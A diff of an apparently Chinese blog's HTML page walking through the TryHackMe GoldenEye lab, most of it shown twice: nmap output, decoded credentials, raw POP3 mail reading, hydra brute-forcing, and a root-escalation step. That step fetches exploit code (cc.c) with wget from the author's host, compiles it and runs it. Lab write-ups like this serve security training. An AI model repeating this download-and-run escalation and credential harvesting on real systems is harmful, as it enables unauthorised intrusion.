+<span class="line"><span>| Issuer: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost</span></span>
+<span class="line"><span>| Public Key type: rsa</span></span>
+<span class="line"><span>| Public Key bits: 2048</span></span>
+<span class="line"><span>| Signature Algorithm: sha256WithRSAEncryption</span></span>
+<span class="line"><span>| Not valid before: 2018-04-24T03:23:52</span></span>
+<span class="line"><span>| Not valid after:  2028-04-23T03:23:52</span></span>
+<span class="line"><span>| MD5:   d039 2e71 c76a 2cb3 e694 ec40 7228 ec63</span></span>
+<span class="line"><span>| SHA-1: 9d6a 92eb 5f9f e9ba 6cbd dc93 55fa 5754 219b 0b77</span></span>
+<span class="line"><span>| -----BEGIN CERTIFICATE-----</span></span>
+<span class="line"><span>| MIIDnTCCAoWgAwIBAgIJAOZHv9ZnCiJ+MA0GCSqGSIb3DQEBCwUAMGUxHDAaBgNV</span></span>
+<span class="line"><span>| BAoME0RvdmVjb3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAG</span></span>
+<span class="line"><span>| A1UEAwwJbG9jYWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDAe</span></span>
+<span class="line"><span>| Fw0xODA0MjQwMzIzNTJaFw0yODA0MjMwMzIzNTJaMGUxHDAaBgNVBAoME0RvdmVj</span></span>
+<span class="line"><span>| b3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAGA1UEAwwJbG9j</span></span>
+<span class="line"><span>| YWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDCCASIwDQYJKoZI</span></span>
+<span class="line"><span>| hvcNAQEBBQADggEPADCCAQoCggEBAMo64gzxBeOvt+rgUQncWU2OJESGR5YJ9Mcd</span></span>
+<span class="line"><span>| h0nF6m0o+zXwvkSx+SW5I3I/mpJugQfsc2lW4txo3xoAbvVgc2kpkkna8ojodTS3</span></span>
+<span class="line"><span>| iUyKXwN3y2KG/jyBcrH+rZcs5FIpt5tDB/F1Uj0cdAUZ+J/v2NEw1w+KjlX2D0Zr</span></span>
+<span class="line"><span>| xpgnJszmEMJ3DxNBc8+JiROMT7V8iYu9/Cd8ulAdS8lSPFE+M9/gZBsRbzRWD3D/</span></span>
+<span class="line"><span>| OtDaPzBTlb6es4NfrfPBanD7zc8hwNL5AypUG/dUhn3k3rjUNplIlVD1lSesI+wM</span></span>
+<span class="line"><span>| 9bIIVo3IFQEqiNnTdFVz4+EOr8hI7SBzsXTOrxtH23NQ6MrGbLUCAwEAAaNQME4w</span></span>
+<span class="line"><span>| HQYDVR0OBBYEFFGO3VTitI69jNHsQzOz/7wwmdfaMB8GA1UdIwQYMBaAFFGO3VTi</span></span>
+<span class="line"><span>| tI69jNHsQzOz/7wwmdfaMAwGA1UdEwQFMAMBAf8wDQYJKoZIhvcNAQELBQADggEB</span></span>
+<span class="line"><span>| AMm4cTA4oSLGXG+wwiJWD/2UjXta7XAAzXofrDfkRmjyPhMTsuwzfUbU+hHsVjCi</span></span>
+<span class="line"><span>| CsjV6LkVxedX4+EQZ+wSa6lXdn/0xlNOk5VpMjYkvff0ODTGTmRrKgZV3L7K/p45</span></span>
+<span class="line"><span>| FI1/vD6ziNUlaTzKFPkmW59oGkdXfdJ06Y7uo7WQALn2FI2ZKecDSK0LonWnA61a</span></span>
+<span class="line"><span>| +gXFctOYRnyMtwiaU2+U49O8/vSDzcyF0wD5ltydCAqCdMTeeo+9DNa2u2IOZ4so</span></span>
+<span class="line"><span>| yPyR+bfnTC45hue/yiyOfzDkBeCGBqXFYcox+EUm0CPESYYNk1siFjjDVUNjPGmm</span></span>
+<span class="line"><span>| e1/vPH7tRtldZFSfflyHUsA=</span></span>
+<span class="line"><span>|_-----END CERTIFICATE-----</span></span>
+<span class="line"><span>|_ssl-date: TLS randomness does not represent time</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>NSE: Script Post-scanning.</span></span>
+<span class="line"><span>NSE: Starting runlevel 1 (of 3) scan.</span></span>
+<span class="line"><span>Initiating NSE at 20:38</span></span>
+<span class="line"><span>Completed NSE at 20:38, 0.00s elapsed</span></span>
+<span class="line"><span>NSE: Starting runlevel 2 (of 3) scan.</span></span>
+<span class="line"><span>Initiating NSE at 20:38</span></span>
+<span class="line"><span>Completed NSE at 20:38, 0.00s elapsed</span></span>
+<span class="line"><span>NSE: Starting runlevel 3 (of 3) scan.</span></span>
+<span class="line"><span>Initiating NSE at 20:38</span></span>
+<span class="line"><span>Completed NSE at 20:38, 0.00s elapsed</span></span>
+<span class="line"><span>Read data files from: /usr/bin/../share/nmap</span></span>
+<span class="line"><span>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .</span></span>
+<span class="line"><span>Nmap done: 1 IP address (1 host up) scanned in 42.11 seconds</span></span>
+<span class="line"><span></span></span></code></pre>
+<h3 id="路径枚举"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#路径枚举"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>路径枚举</h3>
 <p>信息泄露
 <code>Boris</code></p>
-<pre><code>`&#x26;#73;&#x26;#110;&#x26;#118;&#x26;#105;&#x26;#110;&#x26;#99;&#x26;#105;&#x26;#98;&#x26;#108;&#x26;#101;&#x26;#72;&#x26;#97;&#x26;#99;&#x26;#107;&#x26;#51;&#x26;#114;` 是 **HTML 实体编码**（HTML Character Entities），其中每个 `&#x26;#x;` 表示一个字符的 Unicode 编码。具体来说，这些数字是字符的 Unicode 代码点（十进制表示）。
-
-让我们将每个数字转换为对应的字符：
-
-1. `&#x26;#73;` = **I**
-2. `&#x26;#110;` = **n**
-3. `&#x26;#118;` = **v**
-4. `&#x26;#105;` = **i**
-5. `&#x26;#110;` = **n**
-6. `&#x26;#99;` = **c**
-7. `&#x26;#105;` = **i**
-8. `&#x26;#98;` = **b**
-9. `&#x26;#108;` = **l**
-10. `&#x26;#101;` = **e**
-11. `&#x26;#72;` = **H**
-12. `&#x26;#97;` = **a**
-13. `&#x26;#99;` = **c**
-14. `&#x26;#107;` = **k**
-15. `&#x26;#51;` = **3**
-16. `&#x26;#114;` = **r**
-
-将这些字符拼接起来，得到的字符串是：
-
-**"InvincibleHack3r"**
-
-因此，`&#x26;#73;&#x26;#110;&#x26;#118;&#x26;#105;&#x26;#110;&#x26;#99;&#x26;#105;&#x26;#98;&#x26;#108;&#x26;#101;&#x26;#72;&#x26;#97;&#x26;#99;&#x26;#107;&#x26;#51;&#x26;#114;` 是 **"InvincibleHack3r"** 的 HTML 实体编码。
-
-这是一种通过使用数字编码（Unicode 代码点）来表示文本字符的方式，通常用于防止 HTML 中的特殊字符被浏览器错误解析或显示。
-</code></pre>
-<h2 id="漏洞发现">漏洞发现<a class="heading-anchor" aria-label="定位到此小节" href="#漏洞发现">#</a></h2>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>`&#x26;#73;&#x26;#110;&#x26;#118;&#x26;#105;&#x26;#110;&#x26;#99;&#x26;#105;&#x26;#98;&#x26;#108;&#x26;#101;&#x26;#72;&#x26;#97;&#x26;#99;&#x26;#107;&#x26;#51;&#x26;#114;` 是 **HTML 实体编码**（HTML Character Entities），其中每个 `&#x26;#x;` 表示一个字符的 Unicode 编码。具体来说，这些数字是字符的 Unicode 代码点（十进制表示）。</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>让我们将每个数字转换为对应的字符：</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>1. `&#x26;#73;` = **I**</span></span>
+<span class="line"><span>2. `&#x26;#110;` = **n**</span></span>
+<span class="line"><span>3. `&#x26;#118;` = **v**</span></span>
+<span class="line"><span>4. `&#x26;#105;` = **i**</span></span>
+<span class="line"><span>5. `&#x26;#110;` = **n**</span></span>
+<span class="line"><span>6. `&#x26;#99;` = **c**</span></span>
+<span class="line"><span>7. `&#x26;#105;` = **i**</span></span>
+<span class="line"><span>8. `&#x26;#98;` = **b**</span></span>
+<span class="line"><span>9. `&#x26;#108;` = **l**</span></span>
+<span class="line"><span>10. `&#x26;#101;` = **e**</span></span>
+<span class="line"><span>11. `&#x26;#72;` = **H**</span></span>
+<span class="line"><span>12. `&#x26;#97;` = **a**</span></span>
+<span class="line"><span>13. `&#x26;#99;` = **c**</span></span>
+<span class="line"><span>14. `&#x26;#107;` = **k**</span></span>
+<span class="line"><span>15. `&#x26;#51;` = **3**</span></span>
+<span class="line"><span>16. `&#x26;#114;` = **r**</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>将这些字符拼接起来，得到的字符串是：</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>**"InvincibleHack3r"**</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>因此，`&#x26;#73;&#x26;#110;&#x26;#118;&#x26;#105;&#x26;#110;&#x26;#99;&#x26;#105;&#x26;#98;&#x26;#108;&#x26;#101;&#x26;#72;&#x26;#97;&#x26;#99;&#x26;#107;&#x26;#51;&#x26;#114;` 是 **"InvincibleHack3r"** 的 HTML 实体编码。</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>这是一种通过使用数字编码（Unicode 代码点）来表示文本字符的方式，通常用于防止 HTML 中的特殊字符被浏览器错误解析或显示。</span></span></code></pre>
+<h2 id="漏洞发现"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#漏洞发现"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>漏洞发现</h2>
 <p>凭证</p>
-<pre><code>boris
-InvincibleHack3r
-</code></pre>
-<pre><code>端口 55007
-</code></pre>
-<pre><code>Qualified GoldenEye Network Operator Supervisors: 
-Natalya
-Boris
-</code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>boris</span></span>
+<span class="line"><span>InvincibleHack3r</span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>端口 55007</span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>Qualified GoldenEye Network Operator Supervisors: </span></span>
+<span class="line"><span>Natalya</span></span>
+<span class="line"><span>Boris</span></span></code></pre>
 <p><img src="/assets/img/Pasted%20image%2020241118205552.png" alt="" loading="lazy" decoding="async">
 secret1!</p>
-<h2 id="pop命令">pop命令<a class="heading-anchor" aria-label="定位到此小节" href="#pop命令">#</a></h2>
-<pre><code>nc pop.example.com 110
-# Server: +OK POP3 server ready
-USER test@example.com
-# Server: +OK User accepted
-PASS mysecretpassword
-# Server: +OK Mailbox locked and ready
-STAT
-# Server: +OK 2 3200
-LIST
-# Server: +OK 2 messages:
-# Server: 1 1600
-# Server: 2 1600
-RETR 1
-# Server: (邮件内容)
-QUIT
-# Server: +OK Goodbye
-</code></pre>
-<pre><code>Return-Path: &#x3C;root@ubuntu>
-X-Original-To: natalya
-Delivered-To: natalya@ubuntu
-Received: from ok (localhost [127.0.0.1])
-        by ubuntu (Postfix) with ESMTP id D5EDA454B1
-        for &#x3C;natalya>; Tue, 10 Apr 1995 19:45:33 -0700 (PDT)
-Message-Id: &#x3C;20180425024542.D5EDA454B1@ubuntu>
-Date: Tue, 10 Apr 1995 19:45:33 -0700 (PDT)
-From: root@ubuntu
-
-Natalya, please you need to stop breaking boris' codes. Also, you are GNO supervisor for training. I will email you once a student is designated to you.
-
-Also, be cautious of possible network breaches. We have intel that GoldenEye is being sought after by a crime syndicate named Janus.
-.
-</code></pre>
-<pre><code>Return-Path: &#x3C;root@ubuntu>
-X-Original-To: natalya
-Delivered-To: natalya@ubuntu
-Received: from root (localhost [127.0.0.1])
-        by ubuntu (Postfix) with SMTP id 17C96454B1
-        for &#x3C;natalya>; Tue, 29 Apr 1995 20:19:42 -0700 (PDT)
-Message-Id: &#x3C;20180425031956.17C96454B1@ubuntu>
-Date: Tue, 29 Apr 1995 20:19:42 -0700 (PDT)
-From: root@ubuntu
-
-Ok Natalyn I have a new student for you. As this is a new system please let me or boris know if you see any config issues, especially is it's related to security...even if it's not, just enter it in under the guise of "security"...it'll get the change order escalated without much hassle :)
-
-Ok, user creds are:
-
-username: xenia
-password: RCP90rulez!
-
-Boris verified her as a valid contractor so just create the account ok?
-
-And if you didn't have the URL on outr internal Domain: severnaya-station.com/gnocertdir
-**Make sure to edit your host file since you usually work remote off-network....
-
-Since you're a Linux user just point this servers IP to severnaya-station.com in /etc/hosts.
-</code></pre>
+<h2 id="pop命令"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#pop命令"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>pop命令</h2>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>nc pop.example.com 110</span></span>
+<span class="line"><span># Server: +OK POP3 server ready</span></span>
+<span class="line"><span>USER test@example.com</span></span>
+<span class="line"><span># Server: +OK User accepted</span></span>
+<span class="line"><span>PASS mysecretpassword</span></span>
+<span class="line"><span># Server: +OK Mailbox locked and ready</span></span>
+<span class="line"><span>STAT</span></span>
+<span class="line"><span># Server: +OK 2 3200</span></span>
+<span class="line"><span>LIST</span></span>
+<span class="line"><span># Server: +OK 2 messages:</span></span>
+<span class="line"><span># Server: 1 1600</span></span>
+<span class="line"><span># Server: 2 1600</span></span>
+<span class="line"><span>RETR 1</span></span>
+<span class="line"><span># Server: (邮件内容)</span></span>
+<span class="line"><span>QUIT</span></span>
+<span class="line"><span># Server: +OK Goodbye</span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>Return-Path: &#x3C;root@ubuntu></span></span>
+<span class="line"><span>X-Original-To: natalya</span></span>
+<span class="line"><span>Delivered-To: natalya@ubuntu</span></span>
+<span class="line"><span>Received: from ok (localhost [127.0.0.1])</span></span>
+<span class="line"><span>        by ubuntu (Postfix) with ESMTP id D5EDA454B1</span></span>
+<span class="line"><span>        for &#x3C;natalya>; Tue, 10 Apr 1995 19:45:33 -0700 (PDT)</span></span>
+<span class="line"><span>Message-Id: &#x3C;20180425024542.D5EDA454B1@ubuntu></span></span>
+<span class="line"><span>Date: Tue, 10 Apr 1995 19:45:33 -0700 (PDT)</span></span>
+<span class="line"><span>From: root@ubuntu</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Natalya, please you need to stop breaking boris' codes. Also, you are GNO supervisor for training. I will email you once a student is designated to you.</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Also, be cautious of possible network breaches. We have intel that GoldenEye is being sought after by a crime syndicate named Janus.</span></span>
+<span class="line"><span>.</span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>Return-Path: &#x3C;root@ubuntu></span></span>
+<span class="line"><span>X-Original-To: natalya</span></span>
+<span class="line"><span>Delivered-To: natalya@ubuntu</span></span>
+<span class="line"><span>Received: from root (localhost [127.0.0.1])</span></span>
+<span class="line"><span>        by ubuntu (Postfix) with SMTP id 17C96454B1</span></span>
+<span class="line"><span>        for &#x3C;natalya>; Tue, 29 Apr 1995 20:19:42 -0700 (PDT)</span></span>
+<span class="line"><span>Message-Id: &#x3C;20180425031956.17C96454B1@ubuntu></span></span>
+<span class="line"><span>Date: Tue, 29 Apr 1995 20:19:42 -0700 (PDT)</span></span>
+<span class="line"><span>From: root@ubuntu</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Ok Natalyn I have a new student for you. As this is a new system please let me or boris know if you see any config issues, especially is it's related to security...even if it's not, just enter it in under the guise of "security"...it'll get the change order escalated without much hassle :)</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Ok, user creds are:</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>username: xenia</span></span>
+<span class="line"><span>password: RCP90rulez!</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Boris verified her as a valid contractor so just create the account ok?</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>And if you didn't have the URL on outr internal Domain: severnaya-station.com/gnocertdir</span></span>
+<span class="line"><span>**Make sure to edit your host file since you usually work remote off-network....</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Since you're a Linux user just point this servers IP to severnaya-station.com in /etc/hosts.</span></span></code></pre>
 <p><img src="/assets/img/Pasted%20image%2020241118211658.png" alt="" loading="lazy" decoding="async"></p>
-<pre><code>username: xenia
-password: RCP90rulez!
-</code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>username: xenia</span></span>
+<span class="line"><span>password: RCP90rulez!</span></span></code></pre>
 <p><img src="/assets/img/Pasted%20image%2020241118212131.png" alt="" loading="lazy" decoding="async"></p>
 <p>hyrda pop3</p>
 <p>doak
@@ -296,120 +329,115 @@ goat</p>
 <p>email
 Username — dr_doak &#x26; Password — 4England!</p>
 <p><img src="/assets/img/Pasted%20image%2020241118212629.png" alt="" loading="lazy" decoding="async"></p>
-<pre><code>└─$ exiftool for-007.jpg
-ExifTool Version Number         : 13.00
-File Name                       : for-007.jpg
-Directory                       : .
-File Size                       : 15 kB
-File Modification Date/Time     : 2018:04:25 08:40:02+08:00
-File Access Date/Time           : 2024:11:18 21:27:37+08:00
-File Inode Change Date/Time     : 2024:11:18 21:27:37+08:00
-File Permissions                : -rw-r--r--
-File Type                       : JPEG
-File Type Extension             : jpg
-MIME Type                       : image/jpeg
-JFIF Version                    : 1.01
-X Resolution                    : 300
-Y Resolution                    : 300
-Exif Byte Order                 : Big-endian (Motorola, MM)
-Image Description               : eFdpbnRlcjE5OTV4IQ==
-Make                            : GoldenEye
-Resolution Unit                 : inches
-Software                        : linux
-Artist                          : For James
-Y Cb Cr Positioning             : Centered
-Exif Version                    : 0231
-Components Configuration        : Y, Cb, Cr, -
-User Comment                    : For 007
-Flashpix Version                : 0100
-Image Width                     : 313
-Image Height                    : 212
-Encoding Process                : Baseline DCT, Huffman coding
-Bits Per Sample                 : 8
-Color Components                : 3
-Y Cb Cr Sub Sampling            : YCbCr4:4:4 (1 1)
-Image Size                      : 313x212
-Megapixels                      : 0.066
-</code></pre>
-<pre><code>┌──(kali㉿LeoBook)-[~/seclab]
-└─$ echo "eFdpbnRlcjE5OTV4IQ=="|base64 -d
-xWinter1995x!
-</code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>└─$ exiftool for-007.jpg</span></span>
+<span class="line"><span>ExifTool Version Number         : 13.00</span></span>
+<span class="line"><span>File Name                       : for-007.jpg</span></span>
+<span class="line"><span>Directory                       : .</span></span>
+<span class="line"><span>File Size                       : 15 kB</span></span>
+<span class="line"><span>File Modification Date/Time     : 2018:04:25 08:40:02+08:00</span></span>
+<span class="line"><span>File Access Date/Time           : 2024:11:18 21:27:37+08:00</span></span>
+<span class="line"><span>File Inode Change Date/Time     : 2024:11:18 21:27:37+08:00</span></span>
+<span class="line"><span>File Permissions                : -rw-r--r--</span></span>
+<span class="line"><span>File Type                       : JPEG</span></span>
+<span class="line"><span>File Type Extension             : jpg</span></span>
+<span class="line"><span>MIME Type                       : image/jpeg</span></span>
+<span class="line"><span>JFIF Version                    : 1.01</span></span>
+<span class="line"><span>X Resolution                    : 300</span></span>
+<span class="line"><span>Y Resolution                    : 300</span></span>
+<span class="line"><span>Exif Byte Order                 : Big-endian (Motorola, MM)</span></span>
+<span class="line"><span>Image Description               : eFdpbnRlcjE5OTV4IQ==</span></span>
+<span class="line"><span>Make                            : GoldenEye</span></span>
+<span class="line"><span>Resolution Unit                 : inches</span></span>
+<span class="line"><span>Software                        : linux</span></span>
+<span class="line"><span>Artist                          : For James</span></span>
+<span class="line"><span>Y Cb Cr Positioning             : Centered</span></span>
+<span class="line"><span>Exif Version                    : 0231</span></span>
+<span class="line"><span>Components Configuration        : Y, Cb, Cr, -</span></span>
+<span class="line"><span>User Comment                    : For 007</span></span>
+<span class="line"><span>Flashpix Version                : 0100</span></span>
+<span class="line"><span>Image Width                     : 313</span></span>
+<span class="line"><span>Image Height                    : 212</span></span>
+<span class="line"><span>Encoding Process                : Baseline DCT, Huffman coding</span></span>
+<span class="line"><span>Bits Per Sample                 : 8</span></span>
+<span class="line"><span>Color Components                : 3</span></span>
+<span class="line"><span>Y Cb Cr Sub Sampling            : YCbCr4:4:4 (1 1)</span></span>
+<span class="line"><span>Image Size                      : 313x212</span></span>
+<span class="line"><span>Megapixels                      : 0.066</span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>┌──(kali㉿LeoBook)-[~/seclab]</span></span>
+<span class="line"><span>└─$ echo "eFdpbnRlcjE5OTV4IQ=="|base64 -d</span></span>
+<span class="line"><span>xWinter1995x!</span></span></code></pre>
 <p><img src="/assets/img/Pasted%20image%2020241118213042.png" alt="" loading="lazy" decoding="async"></p>
 <p><img src="/assets/img/Pasted%20image%2020241118213448.png" alt="" loading="lazy" decoding="async"></p>
-<h2 id="漏洞利用">漏洞利用<a class="heading-anchor" aria-label="定位到此小节" href="#漏洞利用">#</a></h2>
+<h2 id="漏洞利用"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#漏洞利用"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>漏洞利用</h2>
 <p><img src="/assets/img/Pasted%20image%2020241118215501.png" alt="" loading="lazy" decoding="async"></p>
 <p><img src="/assets/img/Pasted%20image%2020241118215517.png" alt="" loading="lazy" decoding="async"></p>
-<h2 id="webshell">webshell<a class="heading-anchor" aria-label="定位到此小节" href="#webshell">#</a></h2>
-<pre><code>$ id
-id
-uid=33(www-data) gid=33(www-data) groups=33(www-data)
-$
-
-</code></pre>
-<h2 id="usershell">usershell<a class="heading-anchor" aria-label="定位到此小节" href="#usershell">#</a></h2>
-<h2 id="rootshell">rootshell<a class="heading-anchor" aria-label="定位到此小节" href="#rootshell">#</a></h2>
-<pre><code>www-data@ubuntu:/tmp$ wget 10.17.5.121:8888/cc.c
---2024-11-18 06:13:27--  http://10.17.5.121:8888/cc.c
-Connecting to 10.17.5.121:8888... connected.
-HTTP request sent, awaiting response... 200 OK
-Length: 5120 (5.0K) [text/x-csrc]
-Saving to: 'cc.c'
-
-100%[==========================================================================>] 5,120       --.-K/s   in 0s
-
-2024-11-18 06:13:27 (29.3 MB/s) - 'cc.c' saved [5120/5120]
-
-www-data@ubuntu:/tmp$ cc cc.c -o c
-cc.c:94:1: warning: control may reach end of non-void function [-Wreturn-type]
-}
-^
-cc.c:106:12: warning: implicit declaration of function 'unshare' is invalid in C99 [-Wimplicit-function-declaration]
-        if(unshare(CLONE_NEWUSER) != 0)
-           ^
-cc.c:111:17: warning: implicit declaration of function 'clone' is invalid in C99 [-Wimplicit-function-declaration]
-                clone(child_exec, child_stack + (1024*1024), clone_flags, NULL);
-                ^
-cc.c:117:13: warning: implicit declaration of function 'waitpid' is invalid in C99 [-Wimplicit-function-declaration]
-            waitpid(pid, &#x26;status, 0);
-            ^
-cc.c:127:5: warning: implicit declaration of function 'wait' is invalid in C99 [-Wimplicit-function-declaration]
-    wait(NULL);
-    ^
-5 warnings generated.
-www-data@ubuntu:/tmp$ ./c
-spawning threads
-mount #1
-mount #2
-child threads done
-/etc/ld.so.preload created
-creating shared library
-</code></pre>
-<pre><code>child threads done
-/etc/ld.so.preload created
-creating shared library
-# id
-uid=0(root) gid=0(root) groups=0(root),33(www-data)
-# find / -name *flag* 2>/dev/null
-</code></pre>
-<h2 id="知识点回顾">知识点回顾<a class="heading-anchor" aria-label="定位到此小节" href="#知识点回顾">#</a></h2>
-<h2 id="总结">总结<a class="heading-anchor" aria-label="定位到此小节" href="#总结">#</a></h2><!----></article> <!--[0--><div class="mt-12 flex flex-wrap items-center gap-x-3.5 gap-y-1.5 text-[12px] text-ink-2"><!--[--><a href="/tags/%E9%9D%B6%E5%9C%BA/" class="transition-colors hover:text-ink"><span class="text-fade">#</span>靶场</a><a href="/tags/thm/" class="transition-colors hover:text-ink"><span class="text-fade">#</span>THM</a><!--]--></div><!--]--> <nav aria-label="上下篇" class="mt-10 grid gap-6 border-t border-hairline pt-7 sm:grid-cols-2"><!--[0--><a href="/posts/2024/%E6%9C%AA%E6%8E%88%E6%9D%83%E7%94%A8%E6%88%B7%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/" class="group space-y-1"><div class="text-[11.5px] text-ink-2">‹ 上一篇</div> <p class="text-[14px] text-ink transition-opacity group-hover:opacity-70">未授权用户文件上传漏洞</p></a><!--]--> <!--[0--><a href="/posts/2024/lantern/" class="group space-y-1 text-left sm:text-right"><div class="text-[11.5px] text-ink-2">下一篇 ›</div> <p class="text-[14px] text-ink transition-opacity group-hover:opacity-70">lantern</p></a><!--]--></nav> <!--[-1--><!--]--><!----> <!----><!--[0--><aside aria-label="目录" class="fixed top-24 right-8 hidden w-48 opacity-45 transition-opacity duration-200 hover:opacity-100 xl:block"><div class="max-h-[calc(100vh-10rem)] overflow-y-auto"><ul class="space-y-1.5 text-[11.5px] leading-snug"><!--[--><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#题目描述" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">题目描述</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#基本信息" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">基本信息</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#信息搜集" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">信息搜集</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#端口扫描" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">端口扫描</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#路径枚举" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">路径枚举</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#漏洞发现" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞发现</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#pop命令" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">pop命令</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#漏洞利用" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞利用</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#webshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">webshell</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#usershell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">usershell</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#rootshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">rootshell</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#知识点回顾" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">知识点回顾</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#总结" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">总结</a></li><!--]--></ul></div></aside><!--]--> <!--[-1--><!--]--><!----></div><!--]--><!----></main> <footer class="mt-20 pb-20"><div class="ia-sheet"><div class="flex flex-wrap items-center justify-between gap-3 text-[11.5px] text-ink-2"><div class="flex flex-wrap items-center gap-x-3 gap-y-1"><a href="https://github.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">GitHub</a> <span class="text-fade">·</span> <a href="https://x.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">X</a> <span class="text-fade">·</span> <a href="mailto:0xfelixli@gmail.com" class="transition-colors hover:text-ink">Email</a> <span class="text-fade">·</span> <a href="/rss.xml" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">RSS</a></div> <span class="text-[11px] text-fade tabular-nums">© 2026 Felix Leo</span></div></div></footer> <div class="fixed right-0 bottom-0 left-0 z-30 border-t border-hairline bg-bar"><div class="ia-sheet flex h-11 items-center justify-between gap-3"><div class="min-w-0 truncate text-[11.5px] text-ink-2 tabular-nums"><!--[-1--><span>Felix Leo</span><!--]--></div> <div class="flex shrink-0 items-center gap-2"><!--[-1--><!--]--> <button type="button" class="ia-key" 